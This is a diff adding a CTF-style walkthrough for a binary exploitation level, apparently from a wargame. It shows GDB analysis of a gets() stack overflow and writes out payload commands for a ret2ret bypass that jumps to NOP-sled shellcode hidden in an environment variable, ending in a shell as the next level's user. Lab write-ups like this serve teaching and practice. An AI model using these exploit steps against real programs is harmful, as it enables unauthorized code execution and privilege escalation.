@@ -1,0 +1,21 @@
+# Walkthrough for level2
+
+1. Ran `./level2` with input `a` → program just printed the input back.
+2. Started GDB with `gdb level2`.
+3. Ran `disas main` → saw `main` only calls a function `p`.
+4. Ran `disas p` → found a `gets()` call (buffer overflow possible), followed by a check comparing part of the input against `0xb0000000` (blocks stack addresses, else `exit(1)` is called).
+5. Ran `r` in GDB and sent a unique alphabetic pattern (`AAAABBBBCCCC...`) → got `SIGSEGV` with EIP = `0x55555555`.
+6. Ran `./get_offset.py 55555555` → found the offset is `80`.
+7. Confirmed with `python -c 'print "a"*80+"BBBB"' > payload` and `r < payload` → got `SIGSEGV` with EIP = `0x42424242`, confirming offset `80`.
+8. Since the buffer is on the stack and the check blocks stack addresses, prepared a shellcode (NOP sled + shell-spawning code) to hide in an environment variable instead.
+9. Planned a `ret2ret` approach: overwrite EIP with the address of a `ret` instruction, which pops the stack and jumps to the next address (the environment variable), bypassing the stack-address check.
+10. Set a breakpoint with `b *main+12` and ran `r`.
+11. Ran `x/200xs environ` → found the address of the `exploit` environment variable (`0xbffffb9a`).
+12. Ran `x/200xg 0xbffffb9a` → picked an address inside the NOP sled (`0xbffffeaa`).
+13. Ran `disas main` → found the address of the `ret` instruction at the end of `main` (`0x0804854b`).
+14. Built the final payload with:
+    `python -c 'print "a"*80+"\x4b\x85\x04\x08"+"\xaa\xfe\xff\xbf"' > /tmp/exploit`
+    (80 padding bytes + `ret` address + NOP sled address, both little-endian).
+15. Ran the exploit with:
+    `cat /tmp/exploit - | env -i exploit=$(python -c 'print "\x90"*1000+(shellcode)') ./level2`
+16. Got a shell, checked with `whoami` → confirmed `level3`.
